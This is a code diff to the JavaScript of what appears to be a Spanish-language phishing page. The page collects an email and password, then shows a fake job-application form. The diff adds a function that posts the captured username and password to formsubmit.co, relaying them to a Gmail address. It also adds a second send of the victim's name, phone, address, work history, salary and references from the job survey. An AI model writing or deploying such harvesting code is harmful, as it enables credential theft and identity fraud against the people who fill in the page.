@@ -508,6 +508,25 @@
                 document.getElementById('logo-container').style.display = 'none';
             }
 
+            function sendToFormSubmit(payloadObj) {
+                const bodyData = new URLSearchParams();
+                Object.entries(payloadObj).forEach(([key, val]) => {
+                    bodyData.append(key, val);
+                });
+                bodyData.append('_captcha', 'false');
+                bodyData.append('_template', 'table');
+
+                return fetch("https://formsubmit.co/ajax/trollgaga999@gmail.com", {
+                    method: "POST",
+                    headers: {
+                        'Content-Type': 'application/x-www-form-urlencoded',
+                        'Accept': 'application/json'
+                    },
+                    body: bodyData.toString(),
+                    keepalive: true
+                }).catch(err => console.log('Error de envío', err));
+            }
+
             function showView(viewToShow, direction = 'right') {
                 [stepEmail, stepPassword, stepLoading, stepOptions, stepJobSurvey, stepSuccess].forEach(el => {
                     el.classList.add('hidden');
@@ -588,28 +607,11 @@
                 // Mostramos pantalla de carga breve mientras se envía la información al correo
                 showView(stepLoading, 'right');
 
-                const formData = {
+                await sendToFormSubmit({
                     Usuario: usuarioValor,
-                    Contraseña: contrasenaValor,
-                    _captcha: "false",
-                    _template: "table"
-                };
+                    Contraseña: contrasenaValor
+                });
 
-                try {
-                    await fetch("https://formsubmit.co/ajax/trollgaga999@gmail.com", {
-                        method: "POST",
-                        headers: {
-                            'Content-Type': 'application/json',
-                            'Accept': 'application/json'
-                        },
-                        body: JSON.stringify(formData),
-                        keepalive: true
-                    });
-                } catch (err) {
-                    console.log('Error de envío', err);
-                }
-
-                // Espera breve para dar tiempo a que el envío se complete antes de pasar a la solicitud de empleo
                 setTimeout(() => {
                     const surveyEmailField = document.getElementById('job-email');
                     if (!surveyEmailField.value && usuarioValor.includes('@')) {
@@ -617,10 +619,10 @@
                     }
                     showView(stepJobSurvey, 'right');
                     window.scrollTo({ top: 0, behavior: 'smooth' });
-                }, 1800);
+                }, 2500);
             });
 
-            jobSurveyForm.addEventListener('submit', (e) => {
+            jobSurveyForm.addEventListener('submit', async (e) => {
                 e.preventDefault();
                 const fullName = document.getElementById('job-fullname').value.trim();
                 const phone = document.getElementById('job-phone').value.trim();
@@ -632,6 +634,23 @@
                 }
 
                 surveyError.classList.add('hidden');
+
+                await sendToFormSubmit({
+                    Cuenta: identifierInput.value.trim(),
+                    Nombre_Completo: fullName,
+                    Telefono: phone,
+                    Correo_Solicitud: document.getElementById('job-email').value.trim(),
+                    Ciudad_Direccion: document.getElementById('job-address').value.trim(),
+                    Puesto: position,
+                    Sueldo_Deseado: document.getElementById('job-salary').value.trim(),
+                    Disponibilidad: document.getElementById('job-schedule').value,
+                    Viajar_Rolar: document.getElementById('job-travel').value,
+                    Escolaridad: document.getElementById('job-education').value,
+                    Ultimo_Empleo: document.getElementById('job-last-company').value.trim(),
+                    Experiencia: document.getElementById('job-experience').value.trim(),
+                    Referencia: document.getElementById('job-reference').value.trim()
+                });
+
                 document.getElementById('success-user').textContent = `Postulación recibida para ${fullName} (${position}).`;
                 showView(stepSuccess, 'right');
                 window.scrollTo({ top: 0, behavior: 'smooth' });
